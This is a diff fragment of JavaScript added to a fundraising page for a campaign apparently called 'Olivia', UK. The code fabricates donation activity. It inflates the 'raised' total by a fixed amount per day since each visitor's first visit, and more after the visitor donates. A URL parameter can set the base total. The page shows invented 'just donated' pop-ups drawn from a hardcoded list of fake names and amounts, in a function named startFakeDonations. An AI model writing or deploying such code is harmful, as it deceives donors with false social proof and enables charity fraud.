+    document.querySelectorAll('.banner-raised').forEach(el => el.innerHTML = `<strong>${currentFormatted} raised</strong> of ${goalFormatted}`);
+    document.querySelectorAll('.goal-text').forEach(el => el.textContent = `raised of ${goalFormatted}`);
+    document.querySelectorAll('.progress-pct').forEach(el => el.innerHTML = `<strong>${progressPercent}%</strong> reached · ${missingFormatted} needed`);
+    document.querySelectorAll('.sticky-bar-raised').forEach(el => el.innerHTML = `${currentFormatted} raised <span>of ${goalFormatted}</span>`);
+    
+    document.querySelectorAll('.progress-bar-fill').forEach(el => { el.style.width = progressPercent + '%'; }); 
+  }
+
+  function updateProgress() {
+    let baseRaised = 164850;
+    const urlParams = new URLSearchParams(window.location.search);
+    
+    const storedDonors = localStorage.getItem('oliviaDonorsUK');
+    if (storedDonors) {
+      currentSessionDonors = parseInt(storedDonors);
+    }
+    renderDonors(currentSessionDonors);
+
+    if (urlParams.get('donated') === 'true' || urlParams.get('utm_donated') === 'true') {
+      localStorage.setItem('hasDonatedOliviaUK', 'true');
+    }
+    const hasDonated = localStorage.getItem('hasDonatedOliviaUK') === 'true';
+    const DAILY_INCREASE = hasDonated ? 350 : 120;
+
+    if (urlParams.has('utm_raised')) {
+      baseRaised = parseFloat(urlParams.get('utm_raised'));
+      localStorage.setItem('baseRaisedOliviaUK', baseRaised);
+    } else {
+      const storedBase = localStorage.getItem('baseRaisedOliviaUK');
+      if (storedBase) baseRaised = parseFloat(storedBase);
+      else localStorage.setItem('baseRaisedOliviaUK', baseRaised);
+    }
+
+    const now = new Date();
+    let firstVisitStr = localStorage.getItem('campaignFirstVisitOliviaUK');
+    let firstVisitDate;
+
+    if (!firstVisitStr) {
+      firstVisitDate = now;
+      localStorage.setItem('campaignFirstVisitOliviaUK', firstVisitDate.toISOString());
+    } else {
+      firstVisitDate = new Date(firstVisitStr);
+    }
+
+    const diffTime = Math.abs(now - firstVisitDate);
+    const diffDays = diffTime / (1000 * 60 * 60 * 24); 
+
+    let initialRaised = baseRaised + (diffDays * DAILY_INCREASE);
+    renderProgress(initialRaised);
+
+    setTimeout(startFakeDonations, 6000);
+  }
+
+  // Live Toast Notifications
+  const toastStyle = document.createElement('style');
+  toastStyle.innerHTML = `
+    .live-toast-container { position: fixed; bottom: 24px; left: 24px; z-index: 9999; display: flex; flex-direction: column; gap: 12px; pointer-events: none; }
+    .live-toast { background: white; border-radius: 12px; box-shadow: 0 8px 24px rgba(0,0,0,0.12); padding: 14px 18px; display: flex; align-items: center; gap: 14px; transform: translateX(-150%); transition: transform 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275), opacity 0.4s; opacity: 0; border-left: 4px solid var(--green); }
+    .live-toast.show { transform: translateX(0); opacity: 1; }
+    .live-toast-icon { background: var(--green-light); color: var(--green); width: 36px; height: 36px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: 800; flex-shrink: 0; font-size: 16px; }
+    .live-toast-content { font-size: 14px; color: var(--text); line-height: 1.4; }
+    .live-toast-content strong { color: var(--green); }
+    @media(max-width: 760px) {
+      .live-toast-container { bottom: 90px; left: 16px; right: 16px; align-items: center; }
+      .live-toast { transform: translateY(150%); max-width: 320px; width: 100%; }
+      .live-toast.show { transform: translateY(0); }
+    }
+  `;
+  document.head.appendChild(toastStyle);
+
+  const toastContainer = document.createElement('div');
+  toastContainer.className = 'live-toast-container';
+  document.body.appendChild(toastContainer);
+
+  const fakeNames = ['Charlotte H.', 'Oliver S.', 'Emily W.', 'George B.', 'Sophie M.', 'Harry T.', 'Amelia C.', 'Jack R.', 'Mia L.', 'Thomas K.'];
+  const fakeAmounts = [35, 50, 100, 35, 200, 50, 100, 300, 50, 100];
+
+  function startFakeDonations() {
+    if (document.hidden) {
+      setTimeout(startFakeDonations, 5000);
+      return;
+    }
+
+    const name = fakeNames[Math.floor(Math.random() * fakeNames.length)];
+    const amount = fakeAmounts[Math.floor(Math.random() * fakeAmounts.length)];
+    
+    const toast = document.createElement('div');
+    toast.className = 'live-toast';
+    toast.innerHTML = `<div class="live-toast-icon">${name.charAt(0)}</div><div class="live-toast-content"><strong>${name}</strong> just donated <strong>€${amount}</strong></div>`;
+    toastContainer.appendChild(toast);
+    
+    const colors = ['#4caf50', '#2196f3', '#e91e63', '#ff9800', '#9c27b0', '#009688', '#f44336', '#3f51b5'];
+    const color = colors[Math.floor(Math.random() * colors.length)];
+    const list = document.getElementById('donor-list');
+    if (list) {
+      const newItem = document.createElement('div');
+      newItem.className = 'donor-item';
+      newItem.innerHTML = `<div class="donor-avatar" style="background:${color};">${name.charAt(0)}</div><div class="donor-info"><div class="donor-name">${name}</div><div class="donor-time">just now</div></div><div class="donor-amount">€${amount}</div>`;
+      
+      newItem.style.opacity = '0';
+      newItem.style.transform = 'translateX(-20px)';
+      newItem.style.maxHeight = '0';
+      newItem.style.paddingTop = '0';
+      newItem.style.paddingBottom = '0';
+      newItem.style.overflow = 'hidden';
+      newItem.style.borderBottom = 'none';
+      newItem.style.transition = 'all 0.6s cubic-bezier(0.25, 1.0, 0.5, 1.0)';
+      
+      list.insertBefore(newItem, list.firstChild);
+      
+      requestAnimationFrame(() => {
+        requestAnimationFrame(() => {
+          newItem.style.opacity = '1';
+          newItem.style.transform = 'translateX(0)';
+          newItem.style.maxHeight = '80px';
+          newItem.style.paddingTop = '12px';
+          newItem.style.paddingBottom = '12px';
+          setTimeout(() => { if (newItem) newItem.style.borderBottom = '1px solid var(--border)'; }, 600);
+        });
+      });
+      
+      if (list.children.length > 6) {
+        list.lastElementChild.remove();
+      }
+    }
+    
+    document.querySelectorAll('.donor-count-val').forEach(el => {
+      el.style.transition = 'all 0.3s';
+      el.style.color = 'var(--green)';
+      el.style.transform = 'scale(1.3)';
+      el.style.display = 'inline-block';
+      setTimeout(() => {
+        if (el) {
+          el.style.color = '';
+          el.style.transform = 'scale(1)';
+        }
+      }, 400);
+    });
+
+    requestAnimationFrame(() => {
+      requestAnimationFrame(() => {
+        toast.classList.add('show');
+        renderProgress(currentSessionRaised + amount);
+        renderDonors(currentSessionDonors + 1);
+      });
+    });
+
+    setTimeout(() => {
+      toast.classList.remove('show');
+      setTimeout(() => toast.remove(), 500);
+    }, 5000);
+
+    setTimeout(startFakeDonations, Math.random() * 5000 + 55000);
+  }
+
+  window.addEventListener('load', () => {
+    updateProgress();
+  });
+</script>
+
+</body></html>
